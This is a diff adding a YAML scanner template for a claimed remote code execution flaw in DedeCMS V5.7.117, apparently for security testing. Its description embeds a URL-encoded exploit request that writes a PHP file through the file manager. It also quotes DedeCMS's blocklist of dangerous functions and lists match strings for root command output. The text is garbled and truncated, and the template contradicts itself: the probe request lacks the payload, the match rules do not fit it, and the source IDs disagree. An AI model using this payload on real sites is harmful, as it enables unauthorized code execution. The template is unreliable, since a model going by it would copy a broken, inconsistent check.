@@ -1,0 +1,103 @@
+Id:
+VulnIde: 'vuln-Tss-19073'
+Name: 'DedeCMS V5.7.117（最新版） RCE'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/dede/file_manage_view.php?fmdo=newfile&amp;activepath='
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】DedeCMS V5.7.117（最新版） RCE
+  
+  【复现要点（语料节选）】
+  %3C!-- raw HTML omitted --%3E
+  %3Cp%3Efmdo=edit&backurl=&token=2b18c39c9a5fda9fea94ccaec24c62a7&activepath=&filename=cmd.php&str=%3C%3F%3Dmd5%28123456%29%3Bunlink%28__FILE__%29%3B&B1=++%E4%BF%9D+%E5%AD%98++%3C!-- raw HTML omitted --%3E%3C!-- raw HTML omitted --%3E%3C/p%3E
+  %3C!-- raw HTML omitted --%3E
+  %3Cp%3Eglobal $cfg_disable_funs;%3Cbr%3E
+  $cfg_disable_funs = isset($cfg_disable_funs) ? $cfg_disable_funs : 'phpinfo,eval,assert,exec,passthru,shell_exec,system,proc_open,popen,curl_exec,curl_multi_exec,parse_ini_file,show_source,file_put_contents,fsockopen,fopen,fwrite,preg_replace';%3Cbr%3E
+  $cfg_disable_funs = $cfg_disable_funs.',[$]GLOBALS,[$]_GET,[$]_POST,[$]_REQUEST,[$]_FILES,[$]_COOKIE,[$]_SERVER,include,require,create_function,array_map,call_user_func,call_user_func_array,array_filert,getallheaders';%3Cbr%3E
+  foreach (explode(",", $cfg_disable_funs) as $value) {%3Cbr%3E
+  $value = str_replace(" ", "", $value);%3Cbr%3E
+  if(!empty($value) && preg_match("#[^a-z]+['"]%3Cem%3E{$value}['"]%3C/em%3E[\s]*[([{']#i", " {$str}") == TRUE) {%3Cbr%3E
+  $str = dede_htmlspecialchars($str);%3Cbr%3E
+  die("DedeCMS提示：当前页面中存在恶意代码！<pre>{$str}</pre>");%3Cbr%3E
+  }%3Cbr%3E
+  }%3C!-- raw HTML omitted --%3E%3C!-- r
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-49108）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=149108
+  https://mrxn.net/tag/rce
+  https://mrxn.net/tag/%E6%BC%8F%E6%B4%9E
+  https://img.mrxn.net/5c87fa3498f7481abae9849f11dfc9ad.webp
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: DedeCMS V5.7.117（最新版） RCE
+    Description: |
+      【语料描述】DedeCMS V5.7.117（最新版） RCE
+      
+      【复现要点（语料节选）】
+      %3C!-- raw HTML omitted --%3E
+      %3Cp%3Efmdo=edit&backurl=&token=2b18c39c9a5fda9fea94ccaec24c62a7&activepath=&filename=cmd.php&str=%3C%3F%3Dmd5%28123456%29%3Bunlink%28__FILE__%29%3B&B1=++%E4%BF%9D+%E5%AD%98++%3C!-- raw HTML omitted --%3E%3C!-- raw HTML omitted --%3E%3C/p%3E
+      %3C!-- raw HTML omitted --%3E
+      %3Cp%3Eglobal $cfg_disable_funs;%3Cbr%3E
+      $cfg_disable_funs = isset($cfg_disable_funs) ? $cfg_disable_funs : 'phpinfo,eval,assert,exec,passthru,shell_exec,system,proc_open,popen,curl_exec,curl_multi_exec,parse_ini_file,show_source,file_put_contents,fsockopen,fopen,fwrite,preg_replace';%3Cbr%3E
+      $cfg_disable_funs = $cfg_disable_funs.',[$]GLOBALS,[$]_GET,[$]_POST,[$]_REQUEST,[$]_FILES,[$]_COOKIE,[$]_SERVER,include,require,create_function,array_map,call_user_func,call_user_func_array,array_filert,getallheaders';%3Cbr%3E
+      foreach (explode(",", $cfg_disable_funs) as $value) {%3Cbr%3E
+      $value = str_replace(" ", "", $value);%3Cbr%3E
+      if(!empty($value) && preg_match("#[^a-z]+['"]%3Cem%3E{$value}['"]%3C/em%3E[\s]*[([{']#i", " {$str}") == TRUE) {%3Cbr%3E
+      $str = dede_htmlspecialchars($str);%3Cbr%3E
+      die("DedeCMS提示：当前页面中存在恶意代码！<pre>{$str}</pre>");%3Cbr%3E
+      }%3Cbr%3E
+      }%3C!-- raw HTML omitted --%3E%3C!-- r
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-49108）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-49108)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-49108). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
